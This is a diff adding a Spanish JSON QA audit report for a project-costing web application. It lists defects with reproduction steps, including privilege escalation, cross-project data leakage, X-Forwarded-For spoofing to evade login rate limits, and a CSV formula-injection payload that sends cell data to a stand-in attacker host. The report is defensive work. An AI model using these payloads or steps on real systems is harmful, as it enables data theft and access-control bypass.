@@ -1,0 +1,963 @@
+{
+  "fechas": {
+    "funcional": "2026-12-02T15:37:24.744Z",
+    "tecnica": "2026-12-02T15:38:38.550Z",
+    "rendimiento": "2026-12-02T15:41:11.138Z",
+    "ui": "2026-12-02T15:45:13.996Z",
+    "extra": "2026-12-02T15:47:49.384Z",
+    "adversarial": "2026-12-02T15:43:28.278Z"
+  },
+  "resumenSuites": [
+    {
+      "suite": "Funcional (módulos A–K)",
+      "total": 147,
+      "aprobados": 142,
+      "rechazados": 5,
+      "bloqueados": 0,
+      "noEjecutados": 0
+    },
+    {
+      "suite": "Cálculos, BD y seguridad",
+      "total": 39,
+      "aprobados": 36,
+      "rechazados": 3,
+      "bloqueados": 0,
+      "noEjecutados": 0
+    },
+    {
+      "suite": "Rendimiento",
+      "total": 8,
+      "aprobados": 8,
+      "rechazados": 0,
+      "bloqueados": 0,
+      "noEjecutados": 0
+    },
+    {
+      "suite": "UI/UX y E2E",
+      "total": 18,
+      "aprobados": 13,
+      "rechazados": 5,
+      "bloqueados": 0,
+      "noEjecutados": 0
+    },
+    {
+      "suite": "Requisitos transversales",
+      "total": 7,
+      "aprobados": 5,
+      "rechazados": 1,
+      "bloqueados": 0,
+      "noEjecutados": 1
+    },
+    {
+      "suite": "Adversarial (2.ª auditoría)",
+      "total": 18,
+      "aprobados": 6,
+      "rechazados": 12,
+      "bloqueados": 0,
+      "noEjecutados": 0
+    }
+  ],
+  "total": 237,
+  "porEstado": {
+    "APROBADO": 210,
+    "RECHAZADO": 26,
+    "BLOQUEADO": 0,
+    "NO EJECUTADO": 1
+  },
+  "porSev": {
+    "CRÍTICO": 1,
+    "ALTO": 6,
+    "MEDIO": 10,
+    "BAJO": 15
+  },
+  "defectos": [
+    {
+      "codigo": "D-D11",
+      "modulo": "D. Usuarios y roles",
+      "titulo": "Escalada de privilegios: un coordinador puede asignarse a sí mismo roles más poderosos dentro del proyecto",
+      "descripcion": "El permiso core.proyecto.asignar_miembros no limita qué roles se pueden otorgar. Un Coordinador se agrega como Gerencia en su proyecto y obtiene costeo.planilla.anular (y cualquier permiso no-global de ese rol).",
+      "pasos": "1) Usuario coordinador en el proyecto 4. 2) POST /proyectos/4/miembros {idUsuario: propio, idRol: GERENCIA}. 3) POST /planillas/:id/anular.",
+      "esperado": "403: no se pueden otorgar roles con permisos que el actor no posee, ni asignarse roles a sí mismo",
+      "obtenido": "Asignación HTTP 201; anulación HTTP 201",
+      "evidencia": "GERENCIA, COORDINADOR_PROYECTO",
+      "severidad": "CRÍTICO",
+      "prioridad": "Alta",
+      "impacto": "Rompe la segregación de funciones: un coordinador puede anular planillas aprobadas y otorgarse/otorgar permisos de Gerencia.",
+      "recomendacion": "Al asignar miembros: impedir auto-asignación y exigir que los permisos del rol otorgado sean un subconjunto de los permisos efectivos del actor (o restringir la asignación a Gerencia/Administrador).",
+      "suite": "Funcional (módulos A–K)",
+      "suiteId": "funcional",
+      "id": "DEF-001",
+      "casos": "D11"
+    },
+    {
+      "codigo": "D-D13",
+      "modulo": "D. Usuarios y roles",
+      "titulo": "Fuga de información entre proyectos: listados y trazabilidad muestran datos de proyectos no autorizados",
+      "descripcion": "Los permisos de lectura core.venta.ver, core.empresa.ver y catalogo.historial.ver se obtienen con cualquier rol de proyecto (no son \"solo global\"), pero los endpoints que habilitan devuelven datos de TODOS los proyectos: /ventas (procesos, montos referenciales y proyectos vinculados), /empresas/:id (todos sus proyectos), /componentes/:id/trazabilidad (proyecto, empresa, planilla, costos y distribuidor de cada uso) y /usuarios/opciones (correo de todos los usuarios).",
+      "pasos": "1) Usuario con rol Ingeniero de preventa solo en P1. 2) GET /ventas, GET /empresas/:id, GET /componentes/:id/trazabilidad, GET /usuarios/opciones.",
+      "esperado": "Solo datos de proyectos donde el usuario es miembro (o de lectura global si tiene rol global)",
+      "obtenido": "ventas→200 con proyectos [PRY-2026-0005, PRY-2026-0003, PRY-2026-0004]; empresa→ proyectos [PRY-2026-0004, PRY-2026-0003, PRY-2026-0005]; trazabilidad→ proyectos [PRY-2026-0003]; usuarios/opciones→ 7 correos",
+      "severidad": "ALTO",
+      "prioridad": "Alta",
+      "impacto": "Un usuario asignado a un único proyecto puede conocer costos, márgenes futuros, distribuidores, montos de licitaciones y clientes de toda la empresa.",
+      "recomendacion": "Filtrar por visibilidad (filtroVisibilidad) en ventas, empresas/:id, trazabilidad y usuarios/opciones; o marcar esos permisos como soloGlobal y exigirlos explícitamente.",
+      "suite": "Funcional (módulos A–K)",
+      "suiteId": "funcional",
+      "id": "DEF-002",
+      "casos": "D13"
+    },
+    {
+      "codigo": "D-UI-TZ",
+      "modulo": "Interfaz y E2E",
+      "titulo": "Las fechas se muestran un día antes para usuarios en Paraguay (zona horaria)",
+      "descripcion": "Las fechas sin hora (cierre de licitación, inicio/cierre de proyecto) se guardan como medianoche UTC y la UI las convierte a la hora local (UTC−3): 2027-02-10 se muestra como 09 feb. Afecta ficha, dashboard (\"próximos cierres\", días restantes) y listados de ventas.",
+      "pasos": "1) Navegador con zona America/Asuncion. 2) Venta con cierre 2027-02-10. 3) Ver la ficha del proyecto.",
+      "esperado": "10 feb. 2027",
+      "obtenido": "09 feb. 2027",
+      "evidencia": "auditoria/evidencias/ui/UI-TZ-fecha-cierre.png",
+      "severidad": "ALTO",
+      "prioridad": "Alta",
+      "impacto": "Fechas de cierre de licitaciones mostradas un día antes: riesgo de errores de planificación y cálculo de días restantes incorrecto.",
+      "recomendacion": "Tratar las fechas DATE como texto AAAA-MM-DD (sin convertir a Date en la zona local) o formatear con timeZone: \"UTC\"; cambiar fecha_cierre de venta a DATE si no necesita hora.",
+      "suite": "UI/UX y E2E",
+      "suiteId": "ui",
+      "id": "DEF-003",
+      "casos": "UI-TZ"
+    },
+    {
+      "codigo": "D-UI-VENTAS",
+      "modulo": "Interfaz y E2E",
+      "titulo": "Con más de 200 ventas, el formulario de proyecto solo ofrece las 200 más antiguas: las nuevas no se pueden asociar",
+      "descripcion": "El selector \"Venta o licitación\" carga /ventas?pageSize=200 con el orden por defecto (fecha de creación ASCENDENTE) y sin búsqueda: muestra las 200 ventas más ANTIGUAS.",
+      "pasos": "1) Tener más de 200 ventas. 2) Nuevo proyecto. 3) Buscar en el selector la venta creada más recientemente: no figura.",
+      "esperado": "Selector con búsqueda en servidor que incluya las ventas recientes; lo que se muestra coincide con lo que se guarda",
+      "obtenido": "200 opciones de 210; la más reciente no figura",
+      "severidad": "ALTO",
+      "prioridad": "Alta",
+      "impacto": "Pasadas 200 ventas, el flujo principal (asociar un proyecto a una venta nueva) no se puede completar desde la UI.",
+      "recomendacion": "Reemplazar por un combobox con búsqueda en servidor.",
+      "suite": "UI/UX y E2E",
+      "suiteId": "ui",
+      "id": "DEF-004",
+      "casos": "UI-VENTAS"
+    },
+    {
+      "codigo": "D-AD08b1",
+      "modulo": "Adversarial",
+      "titulo": "Totales de planillas en borrador quedan desactualizados al cambiar el monto referencial de la venta",
+      "descripcion": "Los costos administrativos con base \"Monto referencial de la venta\" solo se recalculan cuando se edita la planilla. Tras modificar la venta, la planilla (API, UI, dashboard y exportación) sigue mostrando importes calculados con el monto anterior.",
+      "pasos": "1) Borrador con póliza 2 % sobre monto referencial (100.000). 2) Cambiar el monto de la venta a 200.000. 3) Consultar la planilla.",
+      "esperado": "Recalcular borradores afectados o marcarlos como desactualizados",
+      "obtenido": "gestiones del borrador 2000 (esperado 4000)",
+      "severidad": "ALTO",
+      "prioridad": "Alta",
+      "impacto": "Se puede enviar a revisión/aprobar y exportar una planilla con pólizas calculadas sobre un monto que ya no es el vigente.",
+      "recomendacion": "Al modificar el monto/moneda de una venta (o cambiar la venta de un proyecto), recalcular en la misma transacción las planillas BORRADOR/EN_REVISION afectadas, o recalcular al consultar.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-005",
+      "casos": "AD08b"
+    },
+    {
+      "codigo": "D-AD08b2",
+      "modulo": "Adversarial",
+      "titulo": "No se puede crear una nueva versión de una planilla aprobada si cambió el monto referencial de la venta (error 500)",
+      "descripcion": "La nueva versión copia los costos administrativos y verifica que el total recalculado sea idéntico al de la versión aprobada. Si la base (monto de la venta) cambió, la verificación lanza un error no controlado: HTTP 500 y la planilla queda imposible de versionar (cada reintento falla igual).",
+      "pasos": "1) Planilla aprobada con póliza sobre monto referencial. 2) Cambiar el monto de la venta. 3) POST /planillas/:id/nueva-version (y reintentar).",
+      "esperado": "Nueva versión creada (recalculada con el monto vigente) o 422 con explicación",
+      "obtenido": "HTTP 500 \"Error interno del servidor\"; reintento 500; planillas del proyecto 2 (sin datos parciales)",
+      "severidad": "ALTO",
+      "prioridad": "Alta",
+      "impacto": "Bloquea el flujo de versionado de la planilla (no se puede corregir una planilla aprobada) hasta revertir el monto de la venta.",
+      "recomendacion": "Permitir que la nueva versión recalcule con datos vigentes (y registrar la diferencia), o copiar el monto base como valor fijo; nunca lanzar Error genérico.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-006",
+      "casos": "AD08b"
+    },
+    {
+      "codigo": "D-AD13",
+      "modulo": "Adversarial",
+      "titulo": "El límite de intentos por IP se evade enviando X-Forwarded-For falso a través del frontend",
+      "descripcion": "La API confía en X-Forwarded-For de loopback (Next). Next reenvía la cabecera del cliente, por lo que un atacante elige la IP que usa el limitador y que se registra en la auditoría.",
+      "pasos": "POST /api/auth/login vía el puerto web con X-Forwarded-For distinto en cada intento",
+      "esperado": "429 tras 10 intentos/min desde el mismo cliente; IP real en la auditoría",
+      "obtenido": "control 401,401,401,401,401,401,401,401,401,401,429,429; falsificado 401,401,401,401,401,401,401,401,401,401,401,401,401,401; IP registrada 203.0.113.14",
+      "severidad": "ALTO",
+      "prioridad": "Alta",
+      "impacto": "Anula la protección por IP contra fuerza bruta (queda solo el bloqueo por cuenta) y falsea las IP de auditoría.",
+      "recomendacion": "Configurar el proxy para sobrescribir X-Forwarded-For con la IP real y confiar solo en el último salto conocido; o limitar en el borde.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-007",
+      "casos": "AD13"
+    },
+    {
+      "codigo": "D-H12",
+      "modulo": "H. Servicios y recursos",
+      "titulo": "El costo de referencia de servicios por recursos queda desactualizado al registrar un nuevo tipo de cambio",
+      "descripcion": "El costo almacenado de un servicio POR_RECURSOS solo se recalcula al cambiar sus recursos o el costo de un recurso. Al registrar un nuevo TC, el listado del catálogo muestra un costo calculado con el TC anterior mientras la ficha (desglose) usa el vigente.",
+      "pasos": "1) Servicio con recursos en PYG. 2) POST /tipos-cambio con un TC distinto. 3) Comparar costo_unitario_referencia con desglose.costoUnitarioUsd.",
+      "esperado": "Recalcular servicios dependientes de PYG al registrar un TC, o indicar fecha/TC del costo mostrado",
+      "obtenido": "catálogo 343.877552 USD vs desglose 338.000000 USD (TC 7500)",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "Listados, exportación del catálogo y trazabilidad muestran un costo de referencia distinto al que se aplicará en una planilla nueva.",
+      "recomendacion": "Al registrar un tipo de cambio, recalcular los servicios POR_RECURSOS con recursos en PYG (y registrar historial), o mostrar el TC usado.",
+      "suite": "Funcional (módulos A–K)",
+      "suiteId": "funcional",
+      "id": "DEF-008",
+      "casos": "H12"
+    },
+    {
+      "codigo": "D-S10",
+      "modulo": "Seguridad",
+      "titulo": "Inyección de fórmulas (CSV injection) en la exportación CSV del catálogo",
+      "descripcion": "Descripciones o códigos que comienzan con =, +, - o @ se exportan sin neutralizar. Al abrir el CSV en Excel se interpretan como fórmulas (p. ej. HYPERLINK para exfiltrar datos o DDE).",
+      "pasos": "1) Crear componente con descripción =HYPERLINK(...). 2) GET /componentes/exportar?formato=csv. 3) Abrir en Excel.",
+      "esperado": "Prefijar con apóstrofo o espacio los valores que empiezan con = + - @",
+      "obtenido": "CSV-INJ,\"=HYPERLINK(\"\"http://atacante.test/?d=\"\"&A1,\"\"Ver\"\")\",BIEN,,0,USD,u,,,,,ACTIVO",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "Un usuario con permiso de catálogo (o una importación) puede plantar fórmulas que se ejecutan en el equipo de quien exporta.",
+      "recomendacion": "Sanitizar celdas de texto en la exportación CSV (y validar en la importación).",
+      "suite": "Cálculos, BD y seguridad",
+      "suiteId": "tecnica",
+      "id": "DEF-009",
+      "casos": "S10"
+    },
+    {
+      "codigo": "D-UI-I17",
+      "modulo": "Interfaz y E2E",
+      "titulo": "La vista previa \"Costo total resultante\" del diálogo de costos administrativos ignora el efecto en cascada",
+      "descripcion": "Al modificar una gestión o un costo externo, la vista previa resta el importe anterior y suma el nuevo, pero no recalcula los costos externos/internos que usan subtotales como base. El total mostrado antes de guardar difiere del total real que calcula el backend.",
+      "pasos": "1) Planilla con póliza (1 % componentes), externo 10 % sobre componentes+gestiones, interno 10 % sobre subtotal con externos. 2) Editar la póliza a 20 %. 3) Comparar la vista previa con el total guardado.",
+      "esperado": "Vista previa = total guardado (usar el motor compartido con todas las líneas)",
+      "obtenido": "vista previa 3502.01; total guardado 3600.9600",
+      "evidencia": "auditoria/evidencias/ui/UI-I17-vista-previa.png",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "El usuario decide con un total previsto incorrecto; la diferencia crece con porcentajes altos.",
+      "recomendacion": "Calcular la vista previa con calcularPlanilla() del paquete compartido sobre todas las líneas (ya disponible en el frontend).",
+      "suite": "UI/UX y E2E",
+      "suiteId": "ui",
+      "id": "DEF-010",
+      "casos": "UI-I17"
+    },
+    {
+      "codigo": "D-UI-VENTA-NUEVA",
+      "modulo": "Interfaz y E2E",
+      "titulo": "La venta creada con \"+\" desde el formulario de proyecto se asocia al guardar, pero el selector muestra \"Sin venta asociada\"",
+      "descripcion": "Tras crear una venta con el botón \"+\", el formulario asigna su id al estado interno antes de que la opción exista en el <select>; la pantalla sigue mostrando \"Sin venta asociada\" y, al guardar, el proyecto queda asociado a esa venta. Lo que se ve no coincide con lo que se guarda. Ocurre con pocas ventas (E2E-1: 14 ventas) y con más de 200 (sonda: 211 ventas, la opción ni siquiera aparece).",
+      "pasos": "1) Nuevo proyecto. 2) Botón \"+\" junto a \"Venta o licitación\". 3) Crear venta privada. 4) Observar el selector: \"Sin venta asociada\". 5) Crear proyecto. 6) Abrir el proyecto o consultar la BD: tiene la venta.",
+      "esperado": "El selector muestra la venta recién creada como seleccionada",
+      "obtenido": "Selector: \"Sin venta asociada\" (valor vacío) durante 6 s; BD: proyecto asociado a la venta",
+      "severidad": "MEDIO",
+      "prioridad": "Alta",
+      "impacto": "El usuario cree que el proyecto no tiene venta (puede crear ventas duplicadas o asociar otra) mientras se guarda una asociación que no vio.",
+      "recomendacion": "Esperar a que la lista de ventas se actualice antes de fijar el valor, o agregar la venta creada a las opciones de forma inmediata; verificar con prueba E2E.",
+      "casos": "E2E-1, sonda-venta (salida-sonda-venta.txt, ui/SONDA-venta-selector.png)",
+      "suite": "UI/UX y E2E",
+      "suiteId": "ui",
+      "id": "DEF-011"
+    },
+    {
+      "codigo": "D-AD01",
+      "modulo": "Adversarial",
+      "titulo": "Ediciones concurrentes del detalle de una planilla: la última escritura gana sin aviso (lost update)",
+      "descripcion": "Solo la cabecera de la planilla valida la revisión (bloqueo optimista). Ítems, componentes y costos administrativos no la validan: dos usuarios que editan la misma línea a partir de la misma versión se pisan sin advertencia.",
+      "pasos": "1) Dos usuarios abren la misma planilla. 2) Ambos cambian la cantidad de la misma línea. 3) Ambos reciben 200.",
+      "esperado": "409 al segundo (revisión desactualizada) o fusión explícita",
+      "obtenido": "respuestas 200/200; cantidad final 5.0000; cabecera con revisión vieja → 409",
+      "severidad": "MEDIO",
+      "prioridad": "Alta",
+      "impacto": "Cambios de cantidades o costos de un preventa pueden perderse silenciosamente al trabajar en equipo.",
+      "recomendacion": "Exigir la revisión en todas las mutaciones del detalle (If-Match) y responder 409 con la planilla vigente; avisar en la UI.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-012",
+      "casos": "AD01"
+    },
+    {
+      "codigo": "D-AD04",
+      "modulo": "Adversarial",
+      "titulo": "Operaciones sin idempotencia: un corte de conexión seguido de reintento duplica el registro",
+      "descripcion": "Si la conexión se corta después de que el servidor confirmó la transacción, el cliente no recibe respuesta; al reintentar, la operación se ejecuta de nuevo (componente/ítem/planilla duplicados).",
+      "pasos": "1) POST /items/:id/componentes y cortar la conexión. 2) Reintentar la misma solicitud.",
+      "esperado": "Clave de idempotencia o detección de duplicado reciente",
+      "obtenido": "filas tras corte 1; tras reintento 2",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "Costos duplicados en la planilla si el usuario no revisa (inflan el total).",
+      "recomendacion": "Aceptar Idempotency-Key en altas y reutilizar la respuesta; en la UI, tras un error de red, recargar la planilla antes de reintentar.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-013",
+      "casos": "AD04, AD05"
+    },
+    {
+      "codigo": "D-AD06a",
+      "modulo": "Adversarial",
+      "titulo": "Se pueden incorporar precios de distribuidores INACTIVOS a planillas nuevas",
+      "descripcion": "Al desactivar un distribuidor, sus precios (componente_distribuidor) siguen ACTIVOS y se ofrecen/aceptan al incorporar el componente.",
+      "pasos": "1) Precio de un componente con el distribuidor X. 2) Desactivar X. 3) POST /items/:id/componentes {idDistribuidor: X}.",
+      "esperado": "422 (distribuidor inactivo) y no ofrecerlo en la UI",
+      "obtenido": "HTTP 201",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "Se cotiza con proveedores dados de baja.",
+      "recomendacion": "Validar el estado del distribuidor en el snapshot y filtrar en el diálogo de incorporación.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-014",
+      "casos": "AD06"
+    },
+    {
+      "codigo": "D-AD12",
+      "modulo": "Adversarial",
+      "titulo": "Dos pestañas que renuevan la sesión simultáneamente provocan la revocación de la sesión (cierre forzado)",
+      "descripcion": "El refresh token rota en cada uso y la reutilización se trata como robo: si dos pestañas renuevan casi al mismo tiempo (vence el token de 15 min con ambas abiertas), la segunda presenta un token ya rotado y la sesión completa se revoca.",
+      "pasos": "Enviar dos POST /auth/refresh simultáneos con la misma cookie",
+      "esperado": "Ventana de gracia breve para el token anterior o renovación coordinada entre pestañas",
+      "obtenido": "renovación simultánea 200/200; siguiente 401/401; me 401/401; sesión REUTILIZACION_REFRESH",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "Usuarios con varias pestañas son expulsados periódicamente; puede perderse trabajo no guardado de un formulario.",
+      "recomendacion": "Aceptar el refresh anterior durante unos segundos tras la rotación (o coordinar con BroadcastChannel en la UI).",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-015",
+      "casos": "AD12"
+    },
+    {
+      "codigo": "D-AD15",
+      "modulo": "Adversarial",
+      "titulo": "\"Restaurar costo del catálogo\" cambia silenciosamente el distribuidor elegido por el preferido",
+      "descripcion": "Si la línea tenía un costo modificado, la restauración ignora el distribuidor de la línea y toma el distribuidor preferido del componente (con su precio).",
+      "pasos": "1) Incorporar con distribuidor no preferido (450). 2) Modificar costo (430). 3) Restaurar costo.",
+      "esperado": "Distribuidor original, 450",
+      "obtenido": "distribuidor 1, 400.000000",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "Cambia proveedor y costo de la línea sin que el usuario lo pida; afecta la trazabilidad por distribuidor.",
+      "recomendacion": "Restaurar usando el id_distribuidor de la línea (y avisar si ese precio ya no existe).",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-016",
+      "casos": "AD15"
+    },
+    {
+      "codigo": "D-AD16",
+      "modulo": "Adversarial",
+      "titulo": "Se aplican precios de distribuidor con validez vencida sin advertencia",
+      "descripcion": "El campo \"válido hasta\" de la cotización no se verifica al incorporar el componente.",
+      "pasos": "Precio con vigente_hasta en el pasado → incorporar con ese distribuidor",
+      "esperado": "Rechazo o advertencia explícita (y no ofrecerlo por defecto)",
+      "obtenido": "HTTP 201, costo 300",
+      "severidad": "MEDIO",
+      "prioridad": "Media",
+      "impacto": "Planillas costeadas con cotizaciones vencidas (riesgo de pérdida en licitaciones).",
+      "recomendacion": "Validar vigencia en el snapshot y marcar visualmente las cotizaciones vencidas.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-017",
+      "casos": "AD16"
+    },
+    {
+      "codigo": "D-A08",
+      "modulo": "A. Empresas",
+      "titulo": "Desactivar una empresa con proyectos activos no advierte ni bloquea",
+      "descripcion": "La empresa queda INACTIVA mientras sus proyectos siguen activos y aceptan nuevas planillas. No hay confirmación ni regla definida.",
+      "pasos": "1) Empresa con proyecto activo. 2) PATCH /empresas/:id {estado:INACTIVO}. 3) Crear planilla en el proyecto.",
+      "esperado": "Advertencia/bloqueo o regla explícita sobre proyectos activos",
+      "obtenido": "Desactivación HTTP 200; proyecto sigue IDENTIFICADO; planilla creada HTTP 201",
+      "severidad": "BAJO",
+      "prioridad": "Media",
+      "impacto": "Se puede seguir costeando para clientes dados de baja sin aviso.",
+      "recomendacion": "Definir la regla: impedir si hay proyectos activos o pedir confirmación indicando la cantidad de proyectos afectados.",
+      "suite": "Funcional (módulos A–K)",
+      "suiteId": "funcional",
+      "id": "DEF-018",
+      "casos": "A08"
+    },
+    {
+      "codigo": "D-G07",
+      "modulo": "G. Planillas de costos",
+      "titulo": "Al eliminar el último ítem de un borrador, el siguiente ítem reutiliza su código",
+      "descripcion": "El código de ítem se calcula como máximo existente + 1. Si se elimina el ítem de código más alto, el nuevo ítem recibe el mismo código. La auditoría registra dos ítems distintos con el mismo identificador.",
+      "pasos": "1) Crear ítems 001, 002, 003. 2) Eliminar 003. 3) Crear un ítem nuevo.",
+      "esperado": "Código 004 (los códigos no se reutilizan dentro de la planilla)",
+      "obtenido": "1:001, 2:002, 3:003",
+      "evidencia": "ITEM_CREADO  001 ; ITEM_CREADO  002 ; ITEM_CREADO  003 ; ITEM_ELIMINADO 003  ; ITEM_CREADO  003",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "Ambigüedad en la trazabilidad de borradores (dos ítems distintos con código 003 en la auditoría).",
+      "recomendacion": "Guardar un contador de códigos por planilla (o usar el máximo histórico de la auditoría) para no reutilizar códigos.",
+      "suite": "Funcional (módulos A–K)",
+      "suiteId": "funcional",
+      "id": "DEF-019",
+      "casos": "G07"
+    },
+    {
+      "codigo": "D-H10b",
+      "modulo": "H. Servicios y recursos",
+      "titulo": "Regla de redondeo distinta para el costo de un servicio en el catálogo y en la planilla",
+      "descripcion": "El catálogo calcula el servicio como Σ(cantidad × costo USD) redondeado a 6 decimales; la planilla redondea cada recurso a 4 decimales y luego suma. Con el mismo tipo de cambio, el mismo servicio tiene costos unitarios distintos.",
+      "pasos": "1) Servicio por recursos con recursos en PYG. 2) Comparar costo_unitario_referencia del catálogo con costo_unitario_snapshot al incorporarlo a una planilla con el mismo TC.",
+      "esperado": "Mismo costo unitario",
+      "obtenido": "catálogo 343.877552 / planilla 343.877600 (diferencia 0.000048 USD por unidad)",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "Diferencias de centésimos de centavo por unidad; confunde la conciliación entre catálogo, planilla y trazabilidad.",
+      "recomendacion": "Unificar la regla (una única función en el motor compartido para costo de servicio por recursos).",
+      "suite": "Funcional (módulos A–K)",
+      "suiteId": "funcional",
+      "id": "DEF-020",
+      "casos": "H10b"
+    },
+    {
+      "codigo": "D-M07",
+      "modulo": "Cálculos / mensajes",
+      "titulo": "Valores fuera de rango se rechazan con el mensaje técnico \"numeric field overflow\" sin indicar el campo",
+      "descripcion": "Cantidades, costos o tipos de cambio que exceden la precisión de la columna llegan a PostgreSQL y vuelven como 422 REGLA_INTEGRIDAD \"numeric field overflow\" (inglés, sin campo). En la importación, el usuario no sabe qué fila ni qué columna corregir. El rechazo y el rollback son correctos (BD16, BD17).",
+      "pasos": "1) Línea con cantidad 10^12 o componente con costo 10^15. 2) Guardar.",
+      "esperado": "422 de validación con el campo y el máximo permitido, en español",
+      "obtenido": "422 {\"codigo\":\"REGLA_INTEGRIDAD\",\"message\":\"numeric field overflow\"}",
+      "severidad": "BAJO",
+      "prioridad": "Media",
+      "impacto": "El usuario no puede corregir el dato sin ayuda técnica.",
+      "recomendacion": "Validar máximos en los esquemas zod compartidos (alineados con NUMERIC(p,s)) y traducir el error residual.",
+      "casos": "M07, S09, BD17",
+      "suite": "Cálculos, BD y seguridad",
+      "suiteId": "tecnica",
+      "id": "DEF-021"
+    },
+    {
+      "codigo": "D-S06",
+      "modulo": "Seguridad",
+      "titulo": "Swagger (/api/docs) accesible sin autenticación en modo producción",
+      "descripcion": "La documentación completa de la API (rutas, esquemas, permisos) se publica sin autenticación con NODE_ENV=production.",
+      "pasos": "GET /api/docs sin sesión",
+      "esperado": "Deshabilitada en producción o protegida",
+      "obtenido": "HTTP 200",
+      "severidad": "BAJO",
+      "prioridad": "Media",
+      "impacto": "Facilita el reconocimiento de la superficie de ataque.",
+      "recomendacion": "Montar Swagger solo si NODE_ENV !== production o tras autenticación.",
+      "suite": "Cálculos, BD y seguridad",
+      "suiteId": "tecnica",
+      "id": "DEF-022",
+      "casos": "S06"
+    },
+    {
+      "codigo": "D-S11",
+      "modulo": "Seguridad",
+      "titulo": "El mensaje de cuenta bloqueada permite enumerar correos registrados",
+      "descripcion": "Tras 5 intentos fallidos, una cuenta existente responde CUENTA_BLOQUEADA mientras que un correo inexistente sigue respondiendo CREDENCIALES_INVALIDAS.",
+      "pasos": "6 intentos fallidos contra un correo existente y otro inexistente.",
+      "esperado": "Respuesta indistinguible",
+      "obtenido": "CUENTA_BLOQUEADA vs CREDENCIALES_INVALIDAS",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "Permite confirmar qué correos tienen cuenta (insumo para phishing o fuerza bruta dirigida).",
+      "recomendacion": "Responder el mismo mensaje genérico; informar el bloqueo solo por canal seguro o tras autenticarse.",
+      "suite": "Cálculos, BD y seguridad",
+      "suiteId": "tecnica",
+      "id": "DEF-023",
+      "casos": "S11"
+    },
+    {
+      "codigo": "D-UI-CONFIRM",
+      "modulo": "Interfaz y E2E",
+      "titulo": "Desactivar empresas, componentes y usuarios se ejecuta sin confirmación",
+      "descripcion": "Las opciones \"Desactivar\" del menú de acciones aplican el cambio inmediatamente (a diferencia de eliminar ítem o anular planilla, que sí confirman).",
+      "pasos": "Ficha de empresa → Más acciones → Desactivar empresa",
+      "esperado": "Diálogo de confirmación con el impacto",
+      "obtenido": "empresa pasó a INACTIVO sin confirmar",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "Desactivaciones accidentales (reversibles).",
+      "recomendacion": "Usar el componente Confirmar en todas las desactivaciones.",
+      "suite": "UI/UX y E2E",
+      "suiteId": "ui",
+      "id": "DEF-024",
+      "casos": "UI-CONFIRM"
+    },
+    {
+      "codigo": "D-X04",
+      "modulo": "Requisitos transversales",
+      "titulo": "Prueba de integración dependiente de la fecha del sistema (falla desde el 2026-12-02)",
+      "descripcion": "flujo-completo.spec.ts consulta /componentes/:id/trazabilidad?fecha=2026-12-01 (fecha fija) y espera precios de distribuidor; los precios del escenario se registran con la fecha de ejecución, por lo que desde el día siguiente la consulta no encuentra ninguno. Defecto de la prueba, no de la aplicación (la consulta precioEnFecha se comporta según su definición).",
+      "pasos": "1) Ejecutar pnpm test en una fecha posterior al 2026-12-01.",
+      "esperado": "Suite estable en cualquier fecha",
+      "obtenido": "jest 1 failed, 54 passed, 55 total",
+      "severidad": "BAJO",
+      "prioridad": "Media",
+      "impacto": "La integración continua queda en rojo y oculta regresiones reales.",
+      "recomendacion": "Usar la fecha de ejecución (o un reloj simulado) en la consulta de la prueba.",
+      "suite": "Requisitos transversales",
+      "suiteId": "extra",
+      "id": "DEF-025",
+      "casos": "X04"
+    },
+    {
+      "codigo": "D-AD06b",
+      "modulo": "Adversarial",
+      "titulo": "\"Actualizar costos desde el catálogo\" omite en silencio las líneas con componentes inactivos",
+      "descripcion": "La operación captura el error de cada línea y la deja con su costo anterior sin informar al usuario cuáles no se actualizaron.",
+      "pasos": "1) Planilla con un componente luego desactivado. 2) Nueva versión. 3) POST /planillas/:id/actualizar-costos.",
+      "esperado": "Informe de líneas no actualizadas (con motivo)",
+      "obtenido": "HTTP 201; sin aviso",
+      "severidad": "BAJO",
+      "prioridad": "Media",
+      "impacto": "El usuario cree que todos los costos están al día.",
+      "recomendacion": "Devolver la lista de líneas omitidas y mostrarla en la UI.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-026",
+      "casos": "AD06"
+    },
+    {
+      "codigo": "D-AD10a",
+      "modulo": "Adversarial",
+      "titulo": "Archivos de importación corruptos producen error 500",
+      "descripcion": "Un .xlsx que no es un ZIP válido provoca una excepción no controlada en la lectura (HTTP 500 \"Error interno\").",
+      "pasos": "POST /componentes/importar con un archivo .xlsx corrupto",
+      "esperado": "422 \"Archivo inválido o dañado\"",
+      "obtenido": "xlsx corrupto: 500",
+      "severidad": "BAJO",
+      "prioridad": "Media",
+      "impacto": "Mensaje genérico para el usuario; sin pérdida de datos.",
+      "recomendacion": "Capturar errores de lectura de ExcelJS/CSV y devolver 422.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-027",
+      "casos": "AD10"
+    },
+    {
